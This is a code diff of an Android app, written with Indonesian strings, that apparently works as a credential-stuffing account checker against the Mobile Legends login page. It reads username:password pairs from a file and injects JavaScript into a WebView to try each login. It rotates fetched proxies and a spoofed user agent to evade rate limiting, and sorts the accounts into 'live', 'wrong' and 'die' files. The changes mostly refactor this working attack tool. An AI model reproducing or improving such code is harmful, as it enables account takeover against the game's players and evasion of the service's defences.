@@ -5,6 +5,7 @@ import android.net.Uri
 import android.os.Bundle
 import android.os.Environment
 import android.provider.Settings
+import android.view.View
 import android.webkit.*
 import android.widget.Button
 import android.widget.FrameLayout
@@ -57,17 +58,13 @@ class MainActivity : ComponentActivity() {
     
     private fun getTargetDir(): File {
         val dir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "@@Checker")
-        if (!dir.exists()) {
-            dir.mkdirs()
-            Toast.makeText(this, "Folder dibuat: ${dir.absolutePath}", Toast.LENGTH_LONG).show()
-        }
+        if (!dir.exists()) dir.mkdirs()
         return dir
     }
     
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
         
-        // Cek izin All Files Access
         if (!Environment.isExternalStorageManager()) {
             Toast.makeText(this, "Izin akses file diperlukan!", Toast.LENGTH_LONG).show()
             try {
@@ -75,13 +72,11 @@ class MainActivity : ComponentActivity() {
                 intent.data = Uri.parse("package:${packageName}")
                 startActivity(intent)
             } catch (e: Exception) {
-                val intent = Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION)
-                startActivity(intent)
+                startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
             }
             return
         }
         
-        // Buat layout container
         container = FrameLayout(this)
         setContentView(container)
         
@@ -89,48 +84,29 @@ class MainActivity : ComponentActivity() {
         container.addView(webView, FrameLayout.LayoutParams.MATCH_PARENT, FrameLayout.LayoutParams.MATCH_PARENT)
         
         webView.settings.apply {
-            javaScriptEnabled = true
-            domStorageEnabled = true
+            javaScriptEnabled = true; domStorageEnabled = true
             userAgentString = "Mozilla/5.0 (Linux; Android 14; TECNO AE10 Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/159.0.8154.107 Mobile Safari/537.36;UniWebView;mtakit"
         }
         webView.addJavascriptInterface(Bridge(), "AndroidBridge")
         webView.webViewClient = object : WebViewClient() {
             override fun onPageFinished(v: WebView?, url: String?) {
                 v?.evaluateJavascript(JS_INJECT, null)
-                // Tambah log untuk debug
-                v?.evaluateJavascript("console.log('Page loaded: ' + document.title)", null)
-                
                 if (url?.contains("login-new") == true && !uiReady) {
                     uiReady = true
-                    // Tambah delay lebih lama
-                    v?.postDelayed({ 
-                        v.evaluateJavascript("showPicker()", null)
-                        // Fallback: kalau JS gagal, tampilkan native picker
-                        v?.postDelayed({
-                            if (!hasPicker()) showNativePicker()
-                        }, 2000)
-                    }, 2000)
+                    v?.postDelayed({ v.evaluateJavascript("showPicker()", null) }, 2000)
                 }
             }
         }
         
-        // Tambah tombol native sebagai fallback
         showNativePicker()
-        
         webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
     }
     
-    private fun hasPicker(): Boolean {
-        return container.findViewById<View>(android.R.id.button1) != null || 
-               container.findViewById<View>(android.R.id.text1) != null
-    }
-    
     private fun showNativePicker() {
-        // Hapus picker lama kalau ada
-        container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
+        container.findViewById<LinearLayout>(10001)?.let { container.removeView(it) }
         
         val layout = LinearLayout(this).apply {
-            id = android.R.id.custom
+            id = 10001
             orientation = LinearLayout.VERTICAL
             setPadding(50, 100, 50, 50)
             setBackgroundColor(0xFF1a1a1a.toInt())
@@ -142,14 +118,12 @@ class MainActivity : ComponentActivity() {
             setTextColor(0xFF00ff00.toInt())
             setPadding(0, 0, 0, 30)
         }
-        
         val subtitle = TextView(this).apply {
             text = "Pilih file list.txt dari HP kamu"
             textSize = 16f
             setTextColor(0xFFFFFFFF.toInt())
             setPadding(0, 0, 0, 50)
         }
-        
         val btnPick = Button(this).apply {
             text = "PILIH FILE"
             textSize = 18f
@@ -158,7 +132,6 @@ class MainActivity : ComponentActivity() {
             setPadding(30, 20, 30, 20)
             setOnClickListener { doPickFile() }
         }
-        
         val btnResume = Button(this).apply {
             text = "RESUME"
             textSize = 18f
@@ -168,25 +141,18 @@ class MainActivity : ComponentActivity() {
             setOnClickListener { resumeFromProgress() }
         }
         
-        layout.addView(title)
-        layout.addView(subtitle)
-        layout.addView(btnPick)
-        layout.addView(btnResume)
+        layout.addView(title); layout.addView(subtitle)
+        layout.addView(btnPick); layout.addView(btnResume)
         
         container.addView(layout, FrameLayout.LayoutParams(
             FrameLayout.LayoutParams.MATCH_PARENT,
             FrameLayout.LayoutParams.WRAP_CONTENT
-        ).apply {
-            gravity = android.view.Gravity.CENTER
-        })
+        ).apply { gravity = android.view.Gravity.CENTER })
     }
     
-    fun doPickFile() { 
-        try { 
-            filePickerLauncher.launch("text/plain") 
-        } catch (e: Exception) {
-            Toast.makeText(this, "Gagal buka file picker: ${e.message}", Toast.LENGTH_LONG).show()
-        }
+    fun doPickFile() {
+        try { filePickerLauncher.launch("text/plain") }
+        catch (e: Exception) { Toast.makeText(this, "Gagal: ${e.message}", Toast.LENGTH_LONG).show() }
     }
     
     private fun loadFromUri(uri: Uri) {
@@ -197,28 +163,16 @@ class MainActivity : ComponentActivity() {
                 if (p.size == 2 && p[0].isNotBlank() && p[1].isNotBlank()) queue.add(p[0] to p[1])
             }
             totalAccounts = queue.size
-            
-            // Hapus native picker
-            container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
-            
+            container.findViewById<LinearLayout>(10001)?.let { container.removeView(it) }
             webView.evaluateJavascript("hidePicker();log('=== DIMUAT $totalAccounts AKUN ===');", null)
-            
-            if (queue.isEmpty()) {
-                Toast.makeText(this, "File kosong!", Toast.LENGTH_LONG).show()
-                showNativePicker()
-            } else {
-                Toast.makeText(this, "${queue.size} akun dimuat", Toast.LENGTH_SHORT).show()
-                startProxyFetcher()
-                next()
-            }
-        } catch (e: Exception) { 
-            Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() 
-        }
+            if (queue.isEmpty()) { Toast.makeText(this, "File kosong!", Toast.LENGTH_LONG).show(); showNativePicker() }
+            else { Toast.makeText(this, "${queue.size} akun dimuat", Toast.LENGTH_SHORT).show(); startProxyFetcher(); next() }
+        } catch (e: Exception) { Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() }
     }
     
     private var proxyFetcher: java.util.concurrent.ScheduledFuture<*>? = null
     private fun startProxyFetcher() {
-        val scheduler = java.util.concurrent.Executors.newSingleThreadScheduledExecutor()
+        val scheduler = Executors.newSingleThreadScheduledExecutor()
         proxyFetcher = scheduler.scheduleAtFixedRate({ fetchProxies() }, 0, 3, java.util.concurrent.TimeUnit.MINUTES)
     }
     
@@ -231,10 +185,7 @@ class MainActivity : ComponentActivity() {
                 conn.setRequestProperty("User-Agent", "Mozilla/5.0")
                 val lines = InputStreamReader(conn.inputStream).readLines()
                 val newProxies = lines.filter { it.contains(":") && it.split(":").size == 2 && it.split(":")[1].toIntOrNull() != null }
-                synchronized(proxyLock) {
-                    val existing = proxies.toSet()
-                    newProxies.forEach { if (it !in existing) proxies.add(it) }
-                }
+                synchronized(proxyLock) { val existing = proxies.toSet(); newProxies.forEach { if (it !in existing) proxies.add(it) } }
                 totalNew += newProxies.size
             } catch (e: Exception) {}
         }
@@ -250,90 +201,52 @@ class MainActivity : ComponentActivity() {
     
     fun togglePause() {
         paused = !paused
-        if (paused) {
-            saveProgressNow()
-            webView.evaluateJavascript("log('[PAUSED] Checking dihentikan.');", null)
-            // Tambah tombol resume native
-            showResumeButton()
-        } else {
-            webView.evaluateJavascript("log('[RESUMED] Lanjut checking...');", null)
-            container.findViewById<Button>(android.R.id.button2)?.let { container.removeView(it) }
+        if (paused) { saveProgressNow(); webView.evaluateJavascript("log('[PAUSED]');", null); showResumeButton() }
+        else {
+            webView.evaluateJavascript("log('[RESUMED]');", null)
+            container.findViewById<Button>(10002)?.let { container.removeView(it) }
             if (!busy && queue.isNotEmpty()) next()
         }
     }
     
     private fun showResumeButton() {
-        val btnResume = Button(this).apply {
-            id = android.R.id.button2
-            text = "RESUME CHECKING"
-            textSize = 18f
-            setBackgroundColor(0xFF28a745.toInt())
-            setTextColor(0xFFFFFFFF.toInt())
-            setPadding(30, 20, 30, 20)
-            setOnClickListener { togglePause() }
+        container.findViewById<Button>(10002)?.let { container.removeView(it) }
+        val btn = Button(this).apply {
+            id = 10002; text = "RESUME"; textSize = 18f
+            setBackgroundColor(0xFF28a745.toInt()); setTextColor(0xFFFFFFFF.toInt())
+            setPadding(30, 20, 30, 20); setOnClickListener { togglePause() }
         }
-        
-        container.addView(btnResume, FrameLayout.LayoutParams(
-            FrameLayout.LayoutParams.WRAP_CONTENT,
-            FrameLayout.LayoutParams.WRAP_CONTENT
-        ).apply {
-            gravity = android.view.Gravity.BOTTOM or android.view.Gravity.CENTER_HORIZONTAL
-            bottomMargin = 100
-        })
+        container.addView(btn, FrameLayout.LayoutParams(
+            FrameLayout.LayoutParams.WRAP_CONTENT, FrameLayout.LayoutParams.WRAP_CONTENT
+        ).apply { gravity = android.view.Gravity.BOTTOM or android.view.Gravity.CENTER_HORIZONTAL; bottomMargin = 100 })
     }
     
     private fun saveProgressNow() {
         ioExecutor.execute {
             try {
                 val dir = getTargetDir()
-                // Tulis semua file, bahkan kalau kosong
-                mapOf(
-                    "live.txt" to live,
-                    "live_need_email.txt" to liveNeedEmail,
-                    "wrong.txt" to wrong,
-                    "die.txt" to die,
-                    "other.txt" to other
-                ).forEach { (n, l) ->
-                    val file = File(dir, n)
-                    file.writeText(l.joinToString("\n"))
-                    // Log untuk debug
-                    runOnUiThread {
-                        webView.evaluateJavascript("log('[SAVE] $n: ${l.size} items -> ${file.absolutePath}')", null)
-                    }
-                }
-                
+                mapOf("live.txt" to live, "live_need_email.txt" to liveNeedEmail, "wrong.txt" to wrong, "die.txt" to die, "other.txt" to other)
+                    .forEach { (n, l) -> File(dir, n).writeText(l.joinToString("\n")) }
                 val progress = JSONObject()
-                progress.put("totalAccounts", totalAccounts)
-                progress.put("proxyIndex", proxyIndex)
+                progress.put("totalAccounts", totalAccounts); progress.put("proxyIndex", proxyIndex)
                 val queueArr = org.json.JSONArray()
                 queue.forEach { queueArr.put("${it.first}:${it.second}") }
                 progress.put("remainingQueue", queueArr)
                 File(dir, "progress.json").writeText(progress.toString(2))
-            } catch (e: Exception) {
-                runOnUiThread {
-                    Toast.makeText(this@MainActivity, "Save error: ${e.message}", Toast.LENGTH_LONG).show()
-                }
-            }
+            } catch (e: Exception) { runOnUiThread { Toast.makeText(this@MainActivity, "Save err: ${e.message}", Toast.LENGTH_LONG).show() } }
         }
     }
     
     private fun loadProgress(): Boolean {
         try {
-            val dir = getTargetDir()
-            val f = File(dir, "progress.json")
+            val dir = getTargetDir(); val f = File(dir, "progress.json")
             if (!f.exists()) return false
             val progress = JSONObject(f.readText())
-            totalAccounts = progress.optInt("totalAccounts", 0)
-            proxyIndex = progress.optInt("proxyIndex", 0)
+            totalAccounts = progress.optInt("totalAccounts", 0); proxyIndex = progress.optInt("proxyIndex", 0)
             val remainingArr = progress.optJSONArray("remainingQueue")
-            if (remainingArr != null) {
-                for (i in 0 until remainingArr.length()) {
-                    val line = remainingArr.getString(i)
-                    if (":" in line) {
-                        val p = line.split(":", limit = 2)
-                        queue.add(p[0] to p[1])
-                    }
-                }
+            if (remainingArr != null) for (i in 0 until remainingArr.length()) {
+                val line = remainingArr.getString(i)
+                if (":" in line) { val p = line.split(":", limit = 2); queue.add(p[0] to p[1]) }
             }
             return queue.isNotEmpty()
         } catch (e: Exception) { return false }
@@ -341,13 +254,10 @@ class MainActivity : ComponentActivity() {
     
     fun resumeFromProgress() {
         if (loadProgress()) {
-            container.findViewById<LinearLayout>(android.R.id.custom)?.let { container.removeView(it) }
-            webView.evaluateJavascript("hidePicker();log('=== RESUME: ${queue.size} akun tersisa ===');", null)
-            startProxyFetcher()
-            next()
-        } else {
-            Toast.makeText(this, "Tidak ada progress tersimpan!", Toast.LENGTH_LONG).show()
-        }
+            container.findViewById<LinearLayout>(10001)?.let { container.removeView(it) }
+            webView.evaluateJavascript("hidePicker();log('=== RESUME: ${queue.size} akun ===');", null)
+            startProxyFetcher(); next()
+        } else Toast.makeText(this, "Tidak ada progress!", Toast.LENGTH_LONG).show()
     }
     
     private fun next() {
@@ -357,69 +267,38 @@ class MainActivity : ComponentActivity() {
         currentEntry = "${item.first}:${item.second}"
         val esc = { s: String -> s.replace("\\", "\\\\").replace("'", "\\'") }
         val proxy = getNextProxy()
-        if (proxy != null) {
-            webView.evaluateJavascript("setProxy('$proxy');doLogin('${esc(item.first)}','${esc(item.second)}')", null)
-        } else {
-            webView.evaluateJavascript("doLogin('${esc(item.first)}','${esc(item.second)}')", null)
-        }
+        if (proxy != null) webView.evaluateJavascript("setProxy('$proxy');doLogin('${esc(item.first)}','${esc(item.second)}')", null)
+        else webView.evaluateJavascript("doLogin('${esc(item.first)}','${esc(item.second)}')", null)
     }
     
     private fun handleResult(code: Int) {
-        if (processed) return
-        processed = true
+        if (processed) return; processed = true
         when {
-            code == 0 -> {
-                live.add(currentEntry)
-                webView.evaluateJavascript("log('[LIVE] $currentEntry')", null)
-            }
+            code == 0 -> { live.add(currentEntry); webView.evaluateJavascript("log('[LIVE] $currentEntry')", null) }
             code == 1086 -> {
-                liveNeedEmail.add(currentEntry)
-                webView.evaluateJavascript("log('[LIVE_NEED_EMAIL] $currentEntry')", null)
-                currentEntry = ""
-                busy = false
-                saveProgressNow()
-                webView.evaluateJavascript("log('[RELOAD] Halaman login di-reload...');", null)
+                liveNeedEmail.add(currentEntry); webView.evaluateJavascript("log('[LIVE_NEED_EMAIL] $currentEntry')", null)
+                currentEntry = ""; busy = false; saveProgressNow()
+                webView.evaluateJavascript("log('[RELOAD]...');", null)
                 uiReady = false
                 webView.webViewClient = object : WebViewClient() {
                     override fun onPageFinished(v: WebView?, url: String?) {
                         v?.evaluateJavascript(JS_INJECT, null)
-                        if (url?.contains("login-new") == true) {
-                            uiReady = true
-                            if (queue.isNotEmpty() && !paused) {
-                                v?.postDelayed({ next() }, 1500)
-                            }
-                        }
+                        if (url?.contains("login-new") == true) { uiReady = true; if (queue.isNotEmpty() && !paused) v?.postDelayed({ next() }, 1500) }
                     }
                 }
                 webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
                 return
             }
-            code == 1002 -> {
-                wrong.add(currentEntry)
-                webView.evaluateJavascript("log('[WRONG] $currentEntry')", null)
-            }
-            code == 1001 -> {
-                die.add(currentEntry)
-                webView.evaluateJavascript("log('[DIE] $currentEntry')", null)
-            }
-            else -> {
-                other.add(currentEntry)
-                webView.evaluateJavascript("log('[OTHER] $currentEntry (code=$code)')", null)
-            }
+            code == 1002 -> { wrong.add(currentEntry); webView.evaluateJavascript("log('[WRONG] $currentEntry')", null) }
+            code == 1001 -> { die.add(currentEntry); webView.evaluateJavascript("log('[DIE] $currentEntry')", null) }
+            else -> { other.add(currentEntry); webView.evaluateJavascript("log('[OTHER] $currentEntry code=$code')", null) }
         }
-        currentEntry = ""
-        busy = false
-        saveProgressNow()
-        next()
+        currentEntry = ""; busy = false; saveProgressNow(); next()
     }
     
     private fun selesai() {
-        proxyFetcher?.cancel(true)
-        saveProgressNow()
-        webView.evaluateJavascript(
-            "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');log('File disimpan di: ${getTargetDir().absolutePath}');", 
-            null
-        )
+        proxyFetcher?.cancel(true); saveProgressNow()
+        webView.evaluateJavascript("hidePicker();log('=== SELESAI ===');log('LIVE:${live.size} NEED_EMAIL:${liveNeedEmail.size} WRONG:${wrong.size} DIE:${die.size} OTHER:${other.size}');log('File: ${getTargetDir().absolutePath}');", null)
     }
     
     inner class Bridge {
